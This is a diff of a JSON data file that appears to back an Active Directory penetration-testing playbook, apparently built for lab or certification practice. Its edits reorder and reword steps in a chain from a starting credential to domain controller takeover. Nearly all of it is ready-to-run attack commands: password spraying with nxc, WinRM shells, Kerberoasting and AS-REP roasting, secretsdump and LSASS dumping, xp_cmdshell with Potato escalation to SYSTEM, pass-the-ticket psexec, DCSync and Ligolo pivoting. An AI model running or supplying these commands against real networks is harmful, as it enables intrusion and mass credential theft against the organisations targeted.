@@ -28876,12 +28876,40 @@
   "objective": "Go from the starting credential to the DC by the shortest route, without skipping the checks that need no shell.",
   "commands": [
    {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --matrix",
-    "explanation": "Kali. Every host and protocol in one pass. Pwn3d! on SMB = admin there: go to E. A login with no Pwn3d! is normal for a starting credential: carry on to B",
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Kali. First: does the DC answer? A timeout = it is on an internal subnet behind the first host. Block B talks to the DC, so tunnel before anything else",
     "section": "A · WHAT DOES IT OPEN"
    }
   ],
   "alternatives": [
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "Kali. The starting credential is normally a WinRM (or SSH / RDP) shell on the first host. Use it to carry the tunnel agent",
+    "section": "A · WHAT DOES IT OPEN",
+    "fallback": true,
+    "useWhen": "the DC timed out"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "DC timed out: tunnel through the first host, then carry on from Kali through it",
+    "links": [
+     [
+      "v4-ad-foothold",
+      "First shell"
+     ],
+     [
+      "v3-pivot-0",
+      "Ligolo pivot"
+     ]
+    ],
+    "section": "A · WHAT DOES IT OPEN"
+   },
+   {
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --matrix",
+    "explanation": "Kali. Every host and protocol in one pass. Pwn3d! on SMB = admin there: go to E. A login with no Pwn3d! is normal for a starting credential: carry on to B",
+    "section": "A · WHAT DOES IT OPEN"
+   },
    {
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "Kali. The same pass with plain nxc",
@@ -28894,34 +28922,6 @@
     "explanation": "Kali. The pair as a local account",
     "section": "A · WHAT DOES IT OPEN",
     "fallback": true
-   },
-   {
-    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "explanation": "Kali. Does the DC answer? A timeout = it is on an internal subnet behind the first host. Block B talks to the DC, so tunnel first",
-    "section": "A · WHAT DOES IT OPEN"
-   },
-   {
-    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
-    "explanation": "Kali. The starting credential is normally a WinRM (or SSH / RDP) shell on the first host. Use it to carry the tunnel agent",
-    "section": "A · WHAT DOES IT OPEN",
-    "fallback": true,
-    "useWhen": "the DC timed out"
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "Tunnel through the first host, then run B from Kali through it",
-    "links": [
-     [
-      "v4-ad-foothold",
-      "First shell"
-     ],
-     [
-      "v3-pivot-0",
-      "Ligolo pivot"
-     ]
-    ],
-    "section": "A · WHAT DOES IT OPEN"
    },
    {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
@@ -29011,14 +29011,14 @@
    },
    {
     "cmd": "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth",
-    "explanation": "Kali. Then: enable_xp_cmdshell, xp_cmdshell whoami. Service shell = SeImpersonate = Potato to SYSTEM = go to E",
+    "explanation": "Kali, machine set to the host that accepted MSSQL. Then: enable_xp_cmdshell, xp_cmdshell whoami. Service shell = SeImpersonate = Potato to SYSTEM = go to E",
     "section": "D · USE THE NEW CREDENTIAL",
     "fallback": true,
     "useWhen": "MSSQL accepted the login"
    },
    {
     "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
-    "explanation": "Kali. WinRM says Pwn3d! but SMB does not: a user shell. Loot and escalate on the host, then go to E",
+    "explanation": "Kali, machine set to the host where WinRM says Pwn3d! but SMB does not: a user shell. Loot and escalate on the host, then go to E",
     "section": "D · USE THE NEW CREDENTIAL"
    },
    {
@@ -29062,18 +29062,17 @@
      [
       "v3-ad-newcred-loop",
       "New cred loop"
+     ],
+     [
+      "v3-ad-5",
+      "Spray the password"
      ]
     ],
     "section": "D · USE THE NEW CREDENTIAL"
    },
    {
     "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "explanation": "Kali. SAM, LSA secrets and cached logons in one run",
-    "section": "E · ADMIN ON A HOST: DUMP"
-   },
-   {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -M lsassy",
-    "explanation": "Kali. LSASS: whoever is logged on. A Domain Admin here ends the set",
+    "explanation": "Kali, with the machine at the top set to the host that said Pwn3d!. SAM, LSA secrets and cached logons in one run",
     "section": "E · ADMIN ON A HOST: DUMP"
    },
    {
@@ -29082,6 +29081,11 @@
     "section": "E · ADMIN ON A HOST: DUMP",
     "fallback": true,
     "useWhen": "secretsdump was refused or died half way"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -M lsassy",
+    "explanation": "Kali. LSASS: whoever is logged on. A Domain Admin here ends the set",
+    "section": "E · ADMIN ON A HOST: DUMP"
    },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --interfaces",
@@ -29170,7 +29174,7 @@
   "id": "v10-ref-credtrail-start",
   "phase": "Reference: Credential Trail",
   "title": "1 · Start: what is this credential on each host?",
-  "description": "Step one of the trail. Run the Always first rows with any valid domain credential before working a host, then pick the row that matches what the credential opens. Each row has the command that proves it.",
+  "description": "Step one of the trail. With any valid domain credential, do the Always first rows before working a host, then pick the row that matches what the credential opens. Each row has the command that proves it.",
   "kind": "reference",
   "objective": "Know what the credential you hold lets you take, before choosing a host to work.",
   "env": "kali",
@@ -29215,32 +29219,11 @@
     "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"
    },
    {
-    "see": "1. Kerberoast - any valid domain credential, whatever else it opens",
-    "then": "Kerberoast before anything else: it needs no shell and no admin, and a cracked service account is often the whole path. Hashes printed = real lead. \"Clock skew too great\" or only krbtgt listed = sync your clock to the DC and run it again",
-    "next": "v3-ad-3",
+    "see": "1. Any valid domain credential: Kerberoast first, whatever else it opens",
+    "then": "It needs no shell and no admin, and a cracked service account is often the whole path. Hashes printed = real lead. \"Clock skew too great\" or only krbtgt listed = run it again under dctime. Then AS-REP, shares and BloodHound: block B of the chain",
+    "next": "v10-ref-credtrail-chain",
     "group": "Always first",
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt"
-   },
-   {
-    "see": "2. AS-REP roast - any valid domain credential",
-    "then": "AS-REP roast the user list. A $krb5asrep$ line = real lead; \"No entries found\" = closed, move on",
-    "next": "v3-ad-4",
-    "group": "Always first",
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile asrep.txt"
-   },
-   {
-    "see": "3. Shares - any valid domain credential",
-    "then": "Shares on every host. READ on anything that is not ADMIN$, C$, IPC$, NETLOGON or SYSVOL = read every file in it",
-    "next": "v3-ade-5",
-    "group": "Always first",
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares"
-   },
-   {
-    "see": "4. BloodHound - any valid domain credential",
-    "then": "Collect BloodHound once and mark the account owned. An outbound edge = real lead; none = this account is only a login",
-    "next": "v3-ad-1",
-    "group": "Always first",
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip"
    },
    {
     "see": "SMB says Pwn3d! (local admin on the host)",
@@ -29376,7 +29359,7 @@
     "then": "Export it, point KRB5CCNAME at it and use -k. A shell on the DC = real",
     "next": "v3-adx-0",
     "group": "Straight to the DC",
-    "cmd": "KRB5CCNAME=admin.ccache impacket-psexec -k -no-pass '<DOMAIN>'/'<USER>'@$DC_HOST"
+    "cmd": "KRB5CCNAME=admin.ccache impacket-psexec -k -no-pass '<DOMAIN>'/'<USER>'@$DC_HOST.'<DOMAIN>'"
    },
    {
     "see": "An account with replication rights (BloodHound: DCSync edge)",
@@ -29637,7 +29620,7 @@
     "then": "Pass the ticket / overpass the hash when NTLM is refused",
     "next": "v3-adx-0",
     "group": "Admin on a host",
-    "cmd": "KRB5CCNAME=admin.ccache impacket-psexec -k -no-pass '<DOMAIN>'/'<USER>'@$DC_HOST"
+    "cmd": "KRB5CCNAME=admin.ccache impacket-psexec -k -no-pass '<DOMAIN>'/'<USER>'@$DC_HOST.'<DOMAIN>'"
    },
    {
     "see": "Credential Manager, vault, DPAPI, cmdkey /list",
@@ -29672,7 +29655,7 @@
     "then": "secretsdump the hives offline on Kali: local hashes without being admin",
     "next": "v3-wpe-9",
     "group": "User shell",
-    "cmd": "impacket-secretsdump -sam SAM -system SYSTEM LOCAL"
+    "cmd": "impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL"
    },
    {
     "see": "Winlogon registry (DefaultUserName / DefaultPassword)",
@@ -29789,7 +29772,7 @@
     "then": "A domain identity without a password: export KRB5CCNAME and use -k",
     "next": "v3-adx-0",
     "group": "Linux, database, stuck",
-    "cmd": "KRB5CCNAME=/tmp/krb5cc_1000 nxc smb $DC_IP --use-kcache"
+    "cmd": "KRB5CCNAME=/tmp/krb5cc_1000 nxc smb $DC_HOST.'<DOMAIN>' --use-kcache"
    },
    {
     "see": "A credential that opens nothing new",
@@ -30002,7 +29985,7 @@
     "then": "Use it as it is with -k. It expires in hours, so use it now",
     "next": "v3-adx-0",
     "group": "Ticket or key",
-    "cmd": "KRB5CCNAME=user.ccache nxc smb $DC_IP --use-kcache"
+    "cmd": "KRB5CCNAME=user.ccache nxc smb $DC_HOST.'<DOMAIN>' --use-kcache"
    },
    {
     "see": "AES key (aes256-cts-hmac-sha1-96)",
